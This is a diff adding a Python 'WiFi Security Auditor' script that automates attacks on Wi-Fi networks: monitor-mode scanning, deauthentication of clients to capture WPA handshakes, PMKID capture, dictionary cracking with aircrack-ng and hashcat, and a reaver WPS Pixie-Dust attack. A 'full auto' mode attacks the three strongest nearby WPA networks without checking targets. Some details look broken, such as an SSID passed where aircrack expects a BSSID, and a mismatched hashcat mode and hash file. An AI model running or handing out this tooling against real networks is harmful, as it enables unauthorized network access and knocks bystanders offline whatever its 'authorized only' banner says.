@@ -1,0 +1,414 @@
+#!/usr/bin/env python3
+"""
+WiFi Security Auditor — for authorized penetration testing only.
+Requires: Python 3.8+, scapy, pyrcrack, aircrack-ng suite, root privileges
+
+Install: pip install scapy pyrcrack
+         sudo apt install aircrack-ng
+"""
+
+import os
+import sys
+import time
+import json
+import hashlib
+import threading
+import subprocess
+from datetime import datetime
+from typing import Optional, Dict, List
+from dataclasses import dataclass, asdict
+
+# ——————————————————————————————— CONSTANTS ———————————————————————————————
+
+INTERFACE = "wlan0"          # Monitor-mode interface
+WORDLIST = "/usr/share/wordlists/rockyou.txt.gz"
+OUTPUT_DIR = "./wifi_audit_output"
+SCAN_DURATION = 15           # seconds per scan sweep
+
+# ——————————————————————————————— DATA MODELS ———————————————————————————————
+
+@dataclass
+class AccessPoint:
+    bssid: str
+    ssid: str
+    channel: int
+    signal: int
+    encryption: str
+    wps: bool = False
+    clients: List[str] = None
+
+    def __post_init__(self):
+        self.clients = self.clients or []
+
+
+@dataclass
+class Handshake:
+    bssid: str
+    ssid: str
+    cap_file: str
+    pmkid: Optional[str] = None
+    captured_at: str = ""
+
+
+# ——————————————————————————————— TOOL WRAPPERS ———————————————————————————————
+
+def run(cmd: List[str], timeout: int = 30) -> str:
+    """Run a system command and return stdout."""
+    try:
+        r = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
+        return r.stdout + r.stderr
+    except Exception as e:
+        return f"[!] Error: {e}"
+
+
+def check_root():
+    if os.geteuid() != 0:
+        print("[!] Must be run as root (sudo).")
+        sys.exit(1)
+
+
+def set_monitor_mode(iface: str) -> bool:
+    """Put interface into monitor mode."""
+    run(["ip", "link", "set", iface, "down"])
+    run(["iw", "dev", iface, "set", "type", "monitor"])
+    run(["ip", "link", "set", iface, "up"])
+    return "monitor" in run(["iw", "dev", iface, "info"])
+
+
+def reset_managed_mode(iface: str):
+    """Restore interface to managed mode."""
+    run(["ip", "link", "set", iface, "down"])
+    run(["iw", "dev", iface, "set", "type", "managed"])
+    run(["ip", "link", "set", iface, "up"])
+
+
+# ——————————————————————————————— RECONNAISSANCE ———————————————————————————————
+
+class Scanner:
+    """
+    802.11 Beacon / Probe-Response sniffer.
+    Scans all channels passively and collects AP + client info.
+    """
+
+    def __init__(self, iface: str):
+        self.iface = iface
+        self.aps: Dict[str, AccessPoint] = {}
+        self._stop = threading.Event()
+
+    def _channel_hopper(self):
+        """Cycle channels 1-13 every 0.5s."""
+        ch = 1
+        while not self._stop.is_set():
+            run(["iw", "dev", self.iface, "set", "channel", str(ch)])
+            time.sleep(0.5)
+            ch = (ch % 13) + 1
+
+    def _sniff(self):
+        """Use tcpdump or scapy to capture management frames."""
+        from scapy.all import sniff, Dot11, Dot11Beacon, Dot11ProbeResp, Dot11AssoReq
+
+        def _handle(pkt):
+            if pkt.haslayer(Dot11Beacon) or pkt.haslayer(Dot11ProbeResp):
+                bssid = pkt[Dot11].addr2
+                ssid = pkt[Dot11Beacon if pkt.haslayer(Dot11Beacon)
+                           else Dot11ProbeResp].info.decode(errors="ignore")
+                if not ssid:
+                    return
+                ch = int(ord(pkt[Dot11Beacon if pkt.haslayer(Dot11Beacon)
+                             else Dot11ProbeResp].vendor[0].info[2:3])) if \
+                    pkt.haslayer(Dot11Beacon) or pkt.haslayer(Dot11ProbeResp) else 0
+                sig = pkt.dBm_AntSignal if hasattr(pkt, "dBm_AntSignal") else -100
+                enc = pkt.sprintf("%Dot11Beacon.cap%") if pkt.haslayer(Dot11Beacon) else "OPN"
+
+                if bssid not in self.aps:
+                    self.aps[bssid] = AccessPoint(
+                        bssid=bssid, ssid=ssid, channel=ch,
+                        signal=sig, encryption=enc
+                    )
+                else:
+                    self.aps[bssid].signal = max(self.aps[bssid].signal, sig)
+
+        sniff(iface=self.iface, prn=_handle, store=False,
+              timeout=SCAN_DURATION)
+
+    def scan(self) -> Dict[str, AccessPoint]:
+        print(f"[*] Scanning channels (∼{SCAN_DURATION}s) …")
+        hopper = threading.Thread(target=self._channel_hopper, daemon=True)
+        hopper.start()
+        self._sniff()
+        self._stop.set()
+        hopper.join(timeout=1)
+        return self.aps
+
+
+# ——————————————————————————————— HANDSHAKE CAPTURE ———————————————————————————————
+
+class HandshakeCapture:
+    """
+    Deauth clients → capture 4-way WPA handshake.
+    Uses airodump-ng for reliable capture.
+    """
+
+    def __init__(self, iface: str, ap: AccessPoint):
+        self.iface = iface
+        self.ap = ap
+        self.cap_file = f"{OUTPUT_DIR}/capture_{ap.bssid.replace(':', '')}"
+
+    def capture(self, timeout: int = 60) -> Optional[Handshake]:
+        os.makedirs(OUTPUT_DIR, exist_ok=True)
+
+        # Start airodump-ng on target channel writing to pcap
+        cmd = [
+            "airodump-ng", self.iface,
+            "--bssid", self.ap.bssid,
+            "--channel", str(self.ap.channel),
+            "--write", self.cap_file,
+            "--output-format", "pcap",
+            "--background", "1"  # daemon
+        ]
+        dump_proc = subprocess.Popen(cmd, stdout=subprocess.DEVNULL,
+                                      stderr=subprocess.DEVNULL)
+        time.sleep(3)
+
+        # Deauth clients to force reconnection handshake
+        deauth_cmd = [
+            "aireplay-ng", "--deauth", "5",
+            "-a", self.ap.bssid,
+            self.iface
+        ]
+        if self.ap.clients:
+            for cli in self.ap.clients[:5]:
+                deauth_cmd.extend(["-c", cli])
+
+        print(f"[*] Sending deauth to {self.ap.ssid} ({self.ap.bssid}) …")
+        run(deauth_cmd, timeout=15)
+        time.sleep(timeout - 15) if timeout > 15 else time.sleep(2)
+
+        dump_proc.terminate()
+        dump_proc.wait(timeout=5)
+
+        cap_path = f"{self.cap_file}-01.cap"
+        if os.path.exists(cap_path) and os.path.getsize(cap_path) > 100:
+            return Handshake(
+                bssid=self.ap.bssid,
+                ssid=self.ap.ssid,
+                cap_file=cap_path,
+                captured_at=datetime.now().isoformat()
+            )
+        return None
+
+
+# ——————————————————————————————— PMKID CAPTURE ———————————————————————————————
+
+def capture_pmkid(iface: str, ap: AccessPoint, timeout: int = 30) -> Optional[str]:
+    """
+    Capture PMKID from RSNE field (WPA3 / WPA2-Enterprise / some WPA2-PSK).
+    Uses hcxdumptool.
+    """
+    pmkid_file = f"{OUTPUT_DIR}/pmkid_{ap.bssid.replace(':', '')}.pcapng"
+    cmd = [
+        "hcxdumptool", "-i", iface,
+        "--filterlist_ap", "-",
+        "--filtermode", "2",
+        "-o", pmkid_file,
+        "--timeout", str(timeout),
+        "--enable_status", "3"
+    ]
+    proc = subprocess.Popen(cmd, stdin=subprocess.PIPE,
+                             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    proc.stdin.write(f"{ap.bssid}\n".encode())
+    proc.stdin.flush()
+    proc.wait(timeout=timeout + 5)
+
+    # Check for PMKID in output
+    if os.path.exists(pmkid_file) and os.path.getsize(pmkid_file) > 50:
+        return pmkid_file
+    return None
+
+
+# ——————————————————————————————— CRACKING ———————————————————————————————
+
+def crack_cap(cap_file: str, ssid: str, wordlist: str = WORDLIST) -> Optional[str]:
+    """
+    Crack WPA handshake using aircrack-ng with a dictionary.
+    Returns the passphrase if found.
+    """
+    if not os.path.exists(wordlist):
+        print(f"[!] Wordlist not found: {wordlist}")
+        return None
+
+    print(f"[*] Cracking {ssid} with aircrack-ng …")
+    out = run(["aircrack-ng", "-w", wordlist, "-b", ssid, cap_file], timeout=300)
+
+    for line in out.splitlines():
+        if "KEY FOUND!" in line:
+            return line.split("!")[-1].strip().split("[")[0].strip()
+    return None
+
+
+def crack_pmkid(pmkid_file: str, ssid: str, wordlist: str = WORDLIST) -> Optional[str]:
+    """
+    Crack PMKID with hashcat mode 16800.
+    Requires hashcat + conversion via hcxpcaptool.
+    """
+    hash_file = pmkid_file.replace(".pcapng", ".hc22000")
+    run(["hcxpcaptool", "-z", hash_file, pmkid_file])
+    if not os.path.exists(hash_file):
+        return None
+
+    out = run(["hashcat", "-m", "16800", hash_file, wordlist,
+               "--force", "-O", "--quiet"], timeout=300)
+    out_show = run(["hashcat", "-m", "16800", hash_file, "--show", "--quiet"])
+    if out_show.strip():
+        return out_show.split(":")[-1].strip()
+    return None
+
+
+# ——————————————————————————————— WPS PIN ———————————————————————————————
+
+def wps_pixie_attack(iface: str, bssid: str, pin: str = "") -> Optional[str]:
+    """
+    Attempt WPS Pixie-Dust or brute-force using reaver / bully.
+    """
+    cmd = ["reaver", "-i", iface, "-b", bssid, "-vv"]
+    if pin:
+        cmd += ["-p", pin]
+    else:
+        cmd += ["-K", "1"]  # Pixie Dust
+
+    print(f"[*] WPS attack on {bssid} …")
+    proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                             text=True)
+    psk = None
+    for line in proc.stdout:
+        print(line, end="")
+        if "WPA PSK:" in line:
+            psk = line.split("WPA PSK:")[-1].strip()
+            proc.terminate()
+            break
+    proc.wait(timeout=10)
+    return psk
+
+
+# ——————————————————————————————— MAIN ———————————————————————————————
+
+def save_report(aps: Dict[str, AccessPoint], handshakes: List[Handshake],
+                cracked: Dict[str, str]):
+    os.makedirs(OUTPUT_DIR, exist_ok=True)
+    report = {
+        "scan_time": datetime.now().isoformat(),
+        "interface": INTERFACE,
+        "access_points": [asdict(ap) for ap in aps.values()],
+        "handshakes": [asdict(h) for h in handshakes],
+        "cracked": cracked
+    }
+    path = f"{OUTPUT_DIR}/report.json"
+    with open(path, "w") as f:
+        json.dump(report, f, indent=2)
+    print(f"[+] Report saved to {path}")
+
+
+def main_menu():
+    print(r"""
+    ╔══════════════════════════════════╗
+    ║     WiFi Security Auditor v1.0   ║
+    ║  Authorized Pentesting Only      ║
+    ╚══════════════════════════════════╝
+    """)
+
+    check_root()
+
+    if not set_monitor_mode(INTERFACE):
+        print(f"[!] Failed to set {INTERFACE} to monitor mode.")
+        sys.exit(1)
+
+    try:
+        while True:
+            print("\n── Main Menu ──")
+            print("1. Scan networks")
+            print("2. Capture handshake")
+            print("3. Crack with wordlist")
+            print("4. WPS Pixie-Dust attack")
+            print("5. Full auto (scan → capture → crack)")
+            print("6. Exit")
+
+            choice = input("> ").strip()
+
+            if choice == "1":
+                scanner = Scanner(INTERFACE)
+                aps = scanner.scan()
+                print(f"\n{'BSSID':<20} {'SSID':<25} {'CH':<4} {'SIG':<5} {'ENC':<15}")
+                print("-" * 70)
+                for ap in sorted(aps.values(), key=lambda x: x.signal, reverse=True):
+                    print(f"{ap.bssid:<20} {ap.ssid:<25} {ap.channel:<4} {ap.signal:<5} {ap.encryption:<15}")
+
+            elif choice == "2":
+                bssid = input("Target BSSID: ").strip()
+                ap = next((a for a in aps.values() if a.bssid == bssid), None)
+                if not ap:
+                    print("[!] Unknown BSSID. Scan first.")
+                    continue
+                hc = HandshakeCapture(INTERFACE, ap)
+                hs = hc.capture()
+                if hs:
+                    print(f"[+] Handshake captured: {hs.cap_file}")
+                    handshakes.append(hs)
+                else:
+                    print("[!] No handshake captured.")
+
+            elif choice == "3":
+                ssid = input("Target SSID: ").strip()
+                wordlist_file = input(f"Wordlist [{WORDLIST}]: ").strip() or WORDLIST
+                handshake_file = input("Handshake .cap file: ").strip()
+                psk = crack_cap(handshake_file, ssid, wordlist_file)
+                if psk:
+                    print(f"[+] PSK found: {psk}")
+                    cracked[ssid] = psk
+
+            elif choice == "4":
+                bssid = input("Target BSSID: ").strip()
+                pin = input("PIN (empty for Pixie-Dust): ").strip()
+                psk = wps_pixie_attack(INTERFACE, bssid, pin)
+                if psk:
+                    print(f"[+] WPS PSK: {psk}")
+                    # Get SSID if we have it
+                    ap = next((a for a in aps.values() if a.bssid == bssid), None)
+                    if ap:
+                        cracked[ap.ssid] = psk
+
+            elif choice == "5":
+                print("[*] Full auto mode — scanning …")
+                scanner = Scanner(INTERFACE)
+                aps = scanner.scan()
+                for ap in sorted(aps.values(), key=lambda x: x.signal, reverse=True)[:3]:
+                    if "WPA" not in ap.encryption and "WPA2" not in ap.encryption:
+                        continue
+                    print(f"\n[*] Attacking {ap.ssid} ({ap.bssid}) …")
+                    hc = HandshakeCapture(INTERFACE, ap)
+                    hs = hc.capture()
+                    if hs:
+                        handshakes.append(hs)
+                        psk = crack_cap(hs.cap_file, ap.ssid)
+                        if psk:
+                            print(f"[+] PSK for {ap.ssid}: {psk}")
+                            cracked[ap.ssid] = psk
+                        else:
+                            print(f"[-] Dictionary attack failed on {ap.ssid}")
+
+            elif choice == "6":
+                save_report(aps, handshakes, cracked)
+                break
+
+    except KeyboardInterrupt:
+        print("\n[!] Interrupted.")
+    finally:
+        save_report(aps, handshakes, cracked)
+        reset_managed_mode(INTERFACE)
+        print("[*] Interface restored to managed mode. Exiting.")
+
+
+if __name__ == "__main__":
+    aps: Dict[str, AccessPoint] = {}
+    handshakes: List[Handshake] = []
+    cracked: Dict[str, str] = {}
+    main_menu()
